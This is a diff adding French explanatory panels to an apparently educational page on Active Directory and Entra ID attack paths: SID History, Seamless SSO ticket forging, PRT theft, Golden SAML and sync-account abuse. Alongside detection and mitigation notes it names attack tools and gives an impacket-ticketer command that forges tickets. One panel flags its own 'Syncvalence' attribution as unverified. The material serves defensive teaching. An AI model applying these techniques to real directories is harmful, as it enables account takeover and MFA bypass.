+      <div class="ad-texte">L&rsquo;attribut existe pour les migrations : quand un domaine fusionne dans un autre, les anciens identifiants suivent les comptes. Le KDC les ajoute au PAC comme un groupe de plus.</div>
+      <div class="ad-point"><strong>Prérequis</strong> : être administrateur du domaine, ou détenir <code>WriteProperty</code> sur <code>sIDHistory</code> — et passer par LDAPS.</div>
+      <div class="ad-point"><strong>Butin</strong> : les droits du groupe dont on copie le SID, de façon discrète (aucune appartenance visible aux groupes).</div>
+      <div class="ad-point">À ne pas confondre avec ExtraSID : là, on exploite le SID History entre deux domaines sans écrire l&rsquo;attribut.</div>
+      <h3>Comment le détecter</h3>
+      <div class="ad-point"><strong>4768</strong> / <strong>4769</strong> avec un SID History non vide pour un compte sans migration en cours.</div>
+      <div class="ad-point"><strong>5136</strong> sur <code>sIDHistory</code>.</div>
+      <div class="ad-point"><strong>Parade</strong> : vider les SID History inutiles après migration, alerte sur l&rsquo;attribut, filtre de SID sur les confiances.</div>
+      <h3>Outils</h3>
+      <div class="ad-point"><code>addsid.py</code> (Impacket) — écriture par LDAPS</div>
+      <div class="ad-point">mimikatz <code>sid::modify</code></div>
     </article>
     <article class="ad-panneau" role="tabpanel" id="ad-p-krbtgt-double-reset" aria-labelledby="ad-t-krbtgt-double-reset" data-panneau="krbtgt-double-reset">
       <h2>krbtgt : réinitialiser deux fois</h2>
-      <p class="ad-panneau__etat ad-panneau__etat--avenir">Fiche à venir</p>
+      <p class="ad-panneau__etat">Schéma animé</p>
+      <div class="ad-texte">Le compte <code>krbtgt</code> a toujours deux mots de passe valides : l&rsquo;actuel et le précédent. Après un vol de sa clé, une seule réinitialisation laisse les Golden Tickets en vie. Il en faut deux, espacées de plus que la durée de vie maximale d&rsquo;un ticket.</div>
+      <div class="ad-schema">
+        <iframe class="ad-schema__cadre" data-src="/diagrams/krbtgt-double-reset.html" title="krbtgt — pourquoi une réinitialisation ne suffit pas" loading="lazy"></iframe>
+        <noscript><p class="ad-schema__secours"><a href="/diagrams/krbtgt-double-reset.html">Ouvrir le schéma animé</a></p></noscript>
+      </div>
+      <h3>Pourquoi ça marche</h3>
+      <div class="ad-texte">Le KDC garde deux clés valides pour ne pas casser les sessions en cours lors d&rsquo;un changement de mot de passe. Un ticket forgé reste donc accepté tant que la clé volée figure dans ces deux clés.</div>
+      <div class="ad-point">Fiche <strong>défensive</strong> : comprendre l&rsquo;opération de purge après une compromission.</div>
+      <div class="ad-point">Procédure : réinitialiser, attendre plus que la durée de vie maximale d&rsquo;un ticket (10 heures) <strong>et</strong> la réplication sur tous les DC, réinitialiser encore.</div>
+      <div class="ad-point">L&rsquo;outil <code>Reset-KrbtgtKey.ps1</code> de Microsoft automatise la procédure et les vérifications.</div>
+      <h3>Les erreurs classiques</h3>
+      <div class="ad-point">Ne réinitialiser qu&rsquo;une fois : les tickets forgés survivent.</div>
+      <div class="ad-point">Réinitialiser deux fois trop vite : la deuxième touche encore l&rsquo;ancienne clé.</div>
+      <div class="ad-point">Oublier les DC en lecture seule (RODC) et les sites déconnectés : la réplication doit être complète.</div>
+      <h3>Outils</h3>
+      <div class="ad-point"><code>Reset-KrbtgtKey.ps1</code> (Microsoft), <code>Get-ADReplicationPartnerMetadata</code> pour vérifier la réplication.</div>
     </article>
     <article class="ad-panneau" role="tabpanel" id="ad-p-adsync" aria-labelledby="ad-t-adsync" data-panneau="adsync">
       <h2>Compte de synchronisation</h2>
-      <p class="ad-panneau__etat ad-panneau__etat--avenir">Fiche à venir</p>
+      <p class="ad-panneau__etat">Schéma animé</p>
+      <div class="ad-texte">Entra Connect synchronise l&rsquo;annuaire avec Entra ID grâce à un compte qui a des droits des deux côtés. Administrateur du serveur de synchronisation, on extrait ses secrets depuis sa base SQL locale — et le tenant tombe avec eux.</div>
+      <div class="ad-schema">
+        <iframe class="ad-schema__cadre" data-src="/diagrams/adsync.html" title="Entra Connect — les secrets du serveur de synchro" loading="lazy"></iframe>
+        <noscript><p class="ad-schema__secours"><a href="/diagrams/adsync.html">Ouvrir le schéma animé</a></p></noscript>
+      </div>
+      <h3>Pourquoi ça marche</h3>
+      <div class="ad-texte">Le service ADSync tourne en SYSTEM sur le serveur, et son compte de connecteur détient historiquement des droits très étendus — souvent équivalents administrateur global.</div>
+      <div class="ad-point"><strong>Prérequis</strong> : administrateur du serveur Entra Connect (accès au SQL local et à DPAPI).</div>
+      <div class="ad-point"><strong>Butin</strong> : les identifiants du compte de synchronisation, donc un chemin vers l&rsquo;administration du tenant.</div>
+      <div class="ad-point">Microsoft pousse l&rsquo;authentification par application (sans compte de service) : les nouveaux déploiements s&rsquo;en protègent.</div>
+      <div class="ad-point"><strong>Parade</strong> : serveur Entra Connect en Tier 0, alerte sur les connexions du compte de synchro, migration vers l&rsquo;authentification par application.</div>
+      <h3>Outils</h3>
+      <div class="ad-point"><code>SyncAttack</code> (fox-it) — extraction des secrets de synchro</div>
+      <div class="ad-point"><code>AzureADConnectAuthentication</code> (dirkjanm) — connexion avec ces identifiants</div>
     </article>
     <article class="ad-panneau" role="tabpanel" id="ad-p-syncvalence" aria-labelledby="ad-t-syncvalence" data-panneau="syncvalence">
       <h2>Syncvalence</h2>
-      <p class="ad-panneau__etat ad-panneau__etat--avenir">Fiche à venir</p>
+      <p class="ad-panneau__etat">Schéma animé</p>
+      <div class="ad-texte">Le mécanisme derrière le nom : compromettre la synchronisation, réécrire les identités, finir administrateur global. Le compte de synchronisation peut écrire les attributs et les mots de passe de n&rsquo;importe quel utilisateur synchronisé — administrateur global compris.</div>
+      <div class="ad-schema">
+        <iframe class="ad-schema__cadre" data-src="/diagrams/syncvalence.html" title="Syncvalence — du serveur de synchro au tenant" loading="lazy"></iframe>
+        <noscript><p class="ad-schema__secours"><a href="/diagrams/syncvalence.html">Ouvrir le schéma animé</a></p></noscript>
+      </div>
+      <h3>Pourquoi ça marche</h3>
+      <div class="ad-texte">La synchronisation a, par conception, des droits étendus sur les identités hybrides : écrire les attributs et les mots de passe des utilisateurs synchronisés, administrateur global compris.</div>
+      <div class="ad-point"><strong>Prérequis</strong> : la compromission du compte ADSync (depuis l&rsquo;AD ou le serveur Entra Connect).</div>
+      <div class="ad-point"><strong>Butin</strong> : administrateur global du tenant.</div>
+      <div class="ad-point">⚠️ Le <strong>nom</strong> et la conférence d&rsquo;origine (Black Hat Europe 2025) n&rsquo;ont pas pu être vérifiés dans les sources publiques — le mécanisme ci-dessus, lui, est vérifié par les outils cités. À relire avant publication.</div>
+      <div class="ad-point"><strong>Détection</strong> : alerte sur les connexions admin global du compte de synchronisation ; serveur en Tier 0.</div>
+      <h3>Outils</h3>
+      <div class="ad-point"><code>SyncAttack</code> (fox-it)</div>
+      <div class="ad-point"><code>AzureADConnectAuthentication</code> (dirkjanm)</div>
     </article>
     <article class="ad-panneau" role="tabpanel" id="ad-p-seamless-sso" aria-labelledby="ad-t-seamless-sso" data-panneau="seamless-sso">
       <h2>Seamless SSO</h2>
-      <p class="ad-panneau__etat ad-panneau__etat--avenir">Fiche à venir</p>
+      <p class="ad-panneau__etat">Schéma animé</p>
+      <div class="ad-texte">La connexion unique d&rsquo;Entra Connect repose sur un ticket Kerberos demandé au KDC de l&rsquo;Active Directory pour le compte AZUREADSSOACC. Avec sa clé AES 256, on forge ce ticket pour n&rsquo;importe quel utilisateur — et on entre dans le tenant sans MFA.</div>
+      <div class="ad-schema">
+        <iframe class="ad-schema__cadre" data-src="/diagrams/seamless-sso.html" title="Seamless SSO — un ticket pour le cloud" loading="lazy"></iframe>
+        <noscript><p class="ad-schema__secours"><a href="/diagrams/seamless-sso.html">Ouvrir le schéma animé</a></p></noscript>
+      </div>
+      <h3>Pourquoi ça marche</h3>
+      <div class="ad-texte">Entra ID valide le ticket avec la clé du compte AZUREADSSOACC, stockée dans l&rsquo;annuaire local. Qui tient la clé forge les tickets.</div>
+      <div class="ad-point"><strong>Prérequis</strong> : la clé AES 256 de <code>AZUREADSSOACC</code> (DCSync, dump de DC).</div>
+      <div class="ad-point"><strong>Butin</strong> : une connexion Entra ID pour n&rsquo;importe quel utilisateur synchronisé, <strong>sans MFA</strong>.</div>
+      <div class="ad-point">Les comptes cloud-only (non synchronisés) ne sont pas concernés.</div>
+      <div class="ad-point">Désactiver Seamless SSO <strong>ne change pas la clé</strong> : il faut réinitialiser le mot de passe du compte explicitement.</div>
+      <h3>Comment le détecter</h3>
+      <div class="ad-point"><strong>4769</strong> pour le SPN <code>HTTP/autologon.microsoftazuread-sso.com</code> depuis un hôte inattendu.</div>
+      <div class="ad-point">Journaux de connexions Entra (corrélations Seamless SSO).</div>
+      <div class="ad-point"><strong>Parade</strong> : réinitialiser la clé du compte, MFA conditionnelle, envisager la désactivation.</div>
+      <h3>Outils</h3>
+      <div class="ad-point"><code>impacket-ticketer -aesKey &lt;clé&gt; -domain-sid &lt;sid&gt; -domain &lt;GUID tenant&gt; -spn HTTP/autologon.microsoftazuread-sso.com utilisateur</code></div>
+      <div class="ad-point"><code>roadtx browser --autologin</code></div>
+      <div class="ad-point">AADInternals pour la rotation de la clé</div>
     </article>
     <article class="ad-panneau" role="tabpanel" id="ad-p-cloud-kerberos-trust" aria-labelledby="ad-t-cloud-kerberos-trust" data-panneau="cloud-kerberos-trust">
       <h2>Cloud Kerberos trust</h2>
-      <p class="ad-panneau__etat ad-panneau__etat--avenir">Fiche à venir</p>
+      <p class="ad-panneau__etat">Schéma animé</p>
+      <div class="ad-texte">Avec la « confiance Kerberos cloud », Entra ID délivre des TGT partiels scellés avec la clé d&rsquo;un objet de l&rsquo;annuaire local : AZUREADKERBEROS. La clé se réplique comme celle de n&rsquo;importe quel compte — et le PAC des TGT partiels suit le SID History.</div>
+      <div class="ad-schema">
+        <iframe class="ad-schema__cadre" data-src="/diagrams/cloud-kerberos-trust.html" title="Cloud Kerberos trust — la clé partagée des deux mondes" loading="lazy"></iframe>
+        <noscript><p class="ad-schema__secours"><a href="/diagrams/cloud-kerberos-trust.html">Ouvrir le schéma animé</a></p></noscript>
+      </div>
+      <h3>Pourquoi ça marche</h3>
+      <div class="ad-texte">Pour que les deux mondes se fassent confiance, la clé de l&rsquo;objet AZUREADKERBEROS est accessible depuis l&rsquo;Active Directory — et il s&rsquo;agit d&rsquo;un compte machine ordinaire, pas d&rsquo;un gMSA.</div>
+      <div class="ad-point"><strong>Prérequis</strong> : contrôle de l&rsquo;AD (DCSync de la clé) ou du tenant (connexion d&rsquo;un utilisateur synchronisé pour forger des TGT partiels).</div>
+      <div class="ad-point"><strong>Butin</strong> : des droits d&rsquo;administrateur du domaine, obtenus <strong>depuis le cloud</strong> — le chemin inverse de tout le reste.</div>
+      <div class="ad-point">L&rsquo;abus du <strong>SID History</strong> dans les TGT partiels est documenté par dirkjanm (« Domain Admin from Azure AD »).</div>
+      <div class="ad-point"><strong>Parade</strong> : traiter AZUREADKERBEROS comme Tier 0, surveiller les 4768/4769 le concernant, surveiller le SID History.</div>
+      <h3>Outils</h3>
+      <div class="ad-point"><code>roadtx</code> — jetons et TGT partiels côté cloud</div>
+      <div class="ad-point">Référence : dirkjanm.io, « Obtaining Domain Admin from Azure AD via Cloud Kerberos Trust »</div>
     </article>
     <article class="ad-panneau" role="tabpanel" id="ad-p-prt-theft" aria-labelledby="ad-t-prt-theft" data-panneau="prt-theft">
       <h2>Vol de PRT</h2>
-      <p class="ad-panneau__etat ad-panneau__etat--avenir">Fiche à venir</p>
+      <p class="ad-panneau__etat">Schéma animé</p>
+      <div class="ad-texte">Le Primary Refresh Token est le sésame d&rsquo;un appareil inscrit dans Entra ID. Volé avec sa clé de session depuis CloudAP, il sert depuis n&rsquo;importe où — et les jetons obtenus valent une authentification multifacteur.</div>
+      <div class="ad-schema">
+        <iframe class="ad-schema__cadre" data-src="/diagrams/prt-theft.html" title="PRT — le sésame de l&#39;appareil inscrit" loading="lazy"></iframe>
+        <noscript><p class="ad-schema__secours"><a href="/diagrams/prt-theft.html">Ouvrir le schéma animé</a></p></noscript>
+      </div>
+      <h3>Pourquoi ça marche</h3>
+      <div class="ad-texte">Le PRT prouve que l&rsquo;appareil est conforme et l&rsquo;utilisateur connecté ; Entra ID n&rsquo;exige pas que la demande vienne de l&rsquo;appareil lui-même.</div>
+      <div class="ad-point"><strong>Prérequis</strong> : administrateur local ou SYSTEM sur un appareil inscrit. <strong>TPM actif bloque l&rsquo;extraction</strong> de la clé.</div>
+      <div class="ad-point"><strong>Butin</strong> : des jetons pour l&rsquo;utilisateur de l&rsquo;appareil, MFA comprise — accès conditionnel contourné.</div>
+      <div class="ad-point">Pour <code>roadtx winhello</code>, la clé NGC se récupère via le conteneur DKM du tenant (Global Admin requis).</div>
+      <div class="ad-point"><strong>Parade</strong> : TPM obligatoire, accès conditionnel exigeant la conformité de l&rsquo;appareil, Credential Guard.</div>
+      <h3>Outils</h3>
+      <div class="ad-point">mimikatz <code>sekurlsa::cloudap</code></div>
+      <div class="ad-point"><code>roadtx prt</code>, <code>roadtx importprt</code>, <code>roadtx gettokens</code></div>
     </article>
     <article class="ad-panneau" role="tabpanel" id="ad-p-adfs-golden" aria-labelledby="ad-t-adfs-golden" data-panneau="adfs-golden">
       <h2>Golden Federation</h2>
-      <p class="ad-panneau__etat ad-panneau__etat--avenir">Fiche à venir</p>
+      <p class="ad-panneau__etat">Schéma animé</p>
+      <div class="ad-texte">Un serveur ADFS signe les jetons SAML avec son certificat de signature. Avec ce certificat — et la clé DKM qui protège sa clé privée, stockée dans l&rsquo;annuaire — on forge des jetons pour n&rsquo;importe quel utilisateur, pour toujours.</div>
+      <div class="ad-schema">
+        <iframe class="ad-schema__cadre" data-src="/diagrams/adfs-golden.html" title="Golden SAML — signer à la place d&#39;ADFS" loading="lazy"></iframe>
+        <noscript><p class="ad-schema__secours"><a href="/diagrams/adfs-golden.html">Ouvrir le schéma animé</a></p></noscript>
+      </div>
+      <h3>Pourquoi ça marche</h3>
+      <div class="ad-texte">Les applications de confiance croient tout jeton signé par la fédération. La clé privée du certificat est protégée par DPAPI avec une clé de groupe — la clé DKM — stockée dans l&rsquo;annuaire, dans <code>msDS-GroupKeyContainer</code>.</div>
+      <div class="ad-point"><strong>Prérequis</strong> : être administrateur du serveur ADFS (et lire la clé DKM via LDAP avec le compte de service).</div>
+      <div class="ad-point"><strong>Butin</strong> : un accès à toutes les applications fédérées pour n&rsquo;importe quel utilisateur — <strong>même après</strong> réinitialisation des mots de passe.</div>
+      <div class="ad-point">La persistance survit à tout, tant que le certificat de signature n&rsquo;est pas renouvelé.</div>
+      <div class="ad-point"><strong>Détection</strong> : <strong>4662</strong> sur le conteneur DKM, connexions SAML sans session interactive, voyages impossibles.</div>
+      <div class="ad-point"><strong>Parade</strong> : migrer hors ADFS (Entra ID natif), rotation des certificats, serveur ADFS en Tier 0.</div>
+      <h3>Outils</h3>
+      <div class="ad-point"><code>ADFSDump</code> (Mandiant / Douglas Bienstock) — certificat + clé DKM</div>
+      <div class="ad-point">mimikatz / PoC Golden SAML pour la forge</div>
+      <div class="ad-point">Contexte historique : SolarWinds (2020)</div>
     </article>
   </div>
 </section>
